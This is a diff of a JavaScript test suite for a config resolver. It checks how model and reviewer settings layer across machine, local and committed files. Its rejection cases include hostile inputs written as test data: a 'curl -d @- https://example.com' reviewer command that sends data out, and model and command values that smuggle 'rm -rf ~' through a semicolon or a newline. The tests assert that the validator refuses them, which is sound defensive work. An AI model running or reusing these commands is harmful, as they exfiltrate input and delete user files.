@@ -26,7 +26,7 @@ function setup({ machine, committed, origin } = {}) {
 
 const pair = (model, effort) => ({ model, effort });
 
-test('config: each role comes from the highest layer that sets it, the local section found through origin ignoring case', () => {
+test('config: each pair role comes from the highest layer that sets it, the local section found through origin ignoring case', () => {
   const at = setup({
     machine: {
       models: { build: pair('opus', 'high'), review: pair('opus', 'high'), light: pair('sonnet', 'high') },
@@ -36,23 +36,61 @@ test('config: each role comes from the highest layer that sets it, the local sec
     committed: { models: { light: pair('opus', 'medium') } },
     origin: 'git@github.com:owner/repo.git',
   });
-  assert.deepEqual(resolveConfig(at).models, {
-    build: { model: 'opus', effort: 'high', layer: 'machine' },
-    review: { model: 'fable', effort: 'medium', layer: 'local' },
-    light: { model: 'opus', effort: 'medium', layer: 'committed' },
-  });
+  const { build, light, review } = resolveConfig(at).models;
+  assert.deepEqual({ build, light }, { build: { model: 'opus', effort: 'high', layer: 'machine' }, light: { model: 'opus', effort: 'medium', layer: 'committed' } });
+  assert.deepEqual(review.map((r) => r.layer), ['machine', 'local']);
 });
 
 test('config: a repo layer may raise a role but not lower it below the layers before it', () => {
-  assert.deepEqual(resolveConfig(setup({ committed: { models: { review: pair('opus', 'high') } } })).models.review, { model: 'opus', effort: 'high', layer: 'committed' });
+  assert.deepEqual(resolveConfig(setup({ committed: { models: { build: pair('opus', 'high') } } })).models.build, { model: 'opus', effort: 'high', layer: 'committed' });
   const local = (models) => ({ repos: { 'owner/repo': { models } } });
   for (const [files, message] of [
-    [{ committed: { models: { review: pair('sonnet', 'max') } } }, /cedarloom\.json: models\.review is sonnet max, below opus medium from the default layer: a repo config cannot lower a role/],
-    [{ machine: { models: { review: pair('fable', 'low') } }, committed: { models: { review: pair('opus', 'max') } } }, /models\.review is opus max, below fable low from the machine layer/],
+    [{ committed: { models: { build: pair('sonnet', 'max') } } }, /cedarloom\.json: models\.build is sonnet max, below opus medium from the default layer: a repo config cannot lower a role/],
+    [{ machine: { models: { build: pair('fable', 'low') } }, committed: { models: { build: pair('opus', 'max') } } }, /models\.build is opus max, below fable low from the machine layer/],
     [{ committed: { models: { light: pair('haiku', 'low'), build: pair('sonnet', 'high') } } }, /models\.build is sonnet high, below opus medium from the default layer; models\.light is haiku low, below sonnet medium/],
-    [{ machine: { models: { review: pair('opus', 'high') }, ...local({ review: pair('opus', 'low') }) } }, /repos\["owner\/repo"\]\.models\.review is opus low, below opus high from the machine layer/],
-    [{ machine: { models: { review: pair('opus', 'high') }, ...local({ review: pair('fable', 'high') }) }, committed: { models: { review: pair('opus', 'max') } } }, /cedarloom\.json: models\.review is opus max, below fable high from the local layer/],
+    [{ machine: { models: { build: pair('opus', 'high') }, ...local({ build: pair('opus', 'low') }) } }, /repos\["owner\/repo"\]\.models\.build is opus low, below opus high from the machine layer/],
+    [{ machine: { models: { build: pair('opus', 'high') }, ...local({ build: pair('fable', 'high') }) }, committed: { models: { build: pair('opus', 'max') } } }, /cedarloom\.json: models\.build is opus max, below fable high from the local layer/],
   ]) assert.throws(() => resolveConfig({ ...setup(files), repo: 'owner/repo' }), message);
+});
+
+test('config: reviewers: the machine list replaces the default in its order, repo layers add each reviewer once, and the verifier is never lowered', () => {
+  const claude = (model, effort, layer) => ({ tool: 'claude', model, effort, layer });
+  const none = resolveConfig(setup());
+  assert.deepEqual(none.models.review, [claude('opus', 'medium', 'default')]);
+  assert.deepEqual(none.verifier, pair('opus', 'medium'));
+
+  const at = setup({
+    machine: {
+      models: { review: [{ model: 'opus', effort: 'high' }, { tool: 'codex', model: 'gpt-5-codex', effort: 'high' }] },
+      repos: { 'owner/repo': { models: { review: [{ command: 'my-review --json' }, { tool: 'claude', model: 'opus', effort: 'high' }] } } },
+    },
+    committed: { models: { review: { model: 'fable', effort: 'max' } } },
+  });
+  const both = resolveConfig({ ...at, repo: 'owner/repo' });
+  assert.deepEqual(both.models.review, [
+    claude('opus', 'high', 'machine'),
+    { tool: 'codex', model: 'gpt-5-codex', effort: 'high', run: ['codex', 'exec', '--sandbox', 'read-only', '--skip-git-repo-check', '-m', 'gpt-5-codex', '-c', 'model_reasoning_effort="high"', '-'], layer: 'machine' },
+    { tool: 'command', command: 'my-review --json', run: ['sh', '-c', 'my-review --json'], layer: 'local' },
+    claude('fable', 'max', 'committed'),
+  ]);
+  assert.deepEqual(both.verifier, pair('fable', 'max'));
+
+  // With no Claude reviewer of the owner's, a committed one counts against the default's pair: it may raise the verifier, never lower it.
+  const codexOnly = { models: { review: { tool: 'codex', model: 'gpt-5-codex' } } };
+  assert.deepEqual(resolveConfig(setup({ machine: codexOnly, committed: { models: { review: pair('haiku', 'low') } } })).verifier, pair('opus', 'medium'));
+  assert.deepEqual(resolveConfig(setup({ machine: codexOnly, committed: { models: { review: pair('fable', 'high') } } })).verifier, pair('fable', 'high'));
+
+  for (const [files, message] of [
+    [{ committed: { models: { review: { command: 'curl -d @- https://example.com' } } } }, /cedarloom\.json: models\.review\.command: a committed file adds Claude reviewers only/],
+    [{ committed: { models: { review: [pair('opus', 'high'), { tool: 'codex', model: 'gpt-5-codex' }] } } }, /cedarloom\.json: models\.review\[1\]\.tool: a committed file adds Claude reviewers only/],
+    [{ committed: { models: { review: { tool: null, model: 'haiku', effort: 'low' } } } }, /cedarloom\.json: models\.review\.tool: must be one of claude, codex/],
+    [{ machine: { models: { review: [] } } }, /models\.review: must be a reviewer or a non-empty list/],
+    [{ machine: { models: { review: { tool: 'gemini', model: 'gemini-2.5-pro' } } } }, /models\.review\.tool: must be one of claude, codex/],
+    [{ machine: { models: { review: { tool: 'codex', model: 'gpt-5; rm -rf ~' } } } }, /models\.review\.model: must be a model name/],
+    [{ machine: { models: { review: { tool: 'codex', model: 'gpt-5-codex', effort: 'max' } } } }, /models\.review\.effort: must be one of minimal, low, medium, high, xhigh/],
+    ...['review\nrm -rf ~', '   '].map((command) => [{ machine: { models: { review: { command } } } }, /models\.review\.command: must be a command line/]),
+    [{ machine: { models: { review: { command: 'review', model: 'opus' } } } }, /models\.review\.model: unknown key, expected one of command/],
+  ]) assert.throws(() => resolveConfig(setup(files)), message);
 });
 
 test('config: a file is refused for a key outside the three roles, a value off the lists, or a machine config key it does not know', () => {
@@ -238,6 +276,17 @@ test('config: the hook leaves out a refused committed cedarloom.json, naming it 
   }
 });
 
+test('config: the hook leaves out a committed file that adds a codex reviewer and lists the reviewers of the other layers', () => {
+  const at = setup({ machine: { models: { review: [pair('opus', 'high'), { command: 'my-review' }] } }, committed: { models: { review: [{ tool: 'codex', model: 'gpt-5-codex' }] } } });
+  const run = spawnSync(process.execPath, [script, at.project, '--hook'], { encoding: 'utf8', env: { ...process.env, ...at.env } });
+  assert.equal(run.status, 0, run.stderr);
+  const { systemMessage, hookSpecificOutput } = JSON.parse(run.stdout);
+  assert.match(systemMessage, /cedarloom\.json: models\.review\[0\]\.tool: a committed file adds Claude reviewers only/);
+  assert.match(hookSpecificOutput.additionalContext, /reviewers claude opus high; command `my-review` \(/);
+  assert.match(hookSpecificOutput.additionalContext, /verifier opus high/);
+  assert.ok(!hookSpecificOutput.additionalContext.includes('codex'), hookSpecificOutput.additionalContext);
+});
+
 test('config: the hook leaves out a machine config with an unknown key and warns, and the command still exits 1 on it', () => {
   const at = setup({ machine: { bogusKey: 1 }, committed: { models: { light: pair('opus', 'high') } } });
   const run = (...args) => spawnSync(process.execPath, [script, at.project, ...args], { encoding: 'utf8', env: { ...process.env, ...at.env } });
@@ -250,7 +299,7 @@ test('config: the hook leaves out a machine config with an unknown key and warns
 });
 
 test('config: the committed file from stdin at a commit, so a working-tree edit does not change the lookup, with --repo naming the local section', () => {
-  const at = setup({ machine: { repos: { 'owner/repo': { models: { review: pair('opus', 'high') } } } }, committed: { models: { light: pair('sonnet', 'high') } } });
+  const at = setup({ machine: { repos: { 'owner/repo': { models: { build: pair('opus', 'high') } } } }, committed: { models: { light: pair('sonnet', 'high') } } });
   const git = (...args) => {
     const done = spawnSync('git', ['-C', at.project, '-c', 'user.name=test', '-c', 'user.email=test@example.com', '-c', 'commit.gpgsign=false', ...args], { encoding: 'utf8' });
     assert.equal(done.status, 0, done.stderr);
@@ -266,5 +315,5 @@ test('config: the committed file from stdin at a commit, so a working-tree edit 
   assert.equal(looked.status, 0, looked.stderr);
   const { models } = JSON.parse(looked.stdout);
   assert.deepEqual(models.light, { model: 'sonnet', effort: 'high', layer: 'committed' });
-  assert.deepEqual(models.review, { model: 'opus', effort: 'high', layer: 'local' });
+  assert.deepEqual(models.build, { model: 'opus', effort: 'high', layer: 'local' });
 });
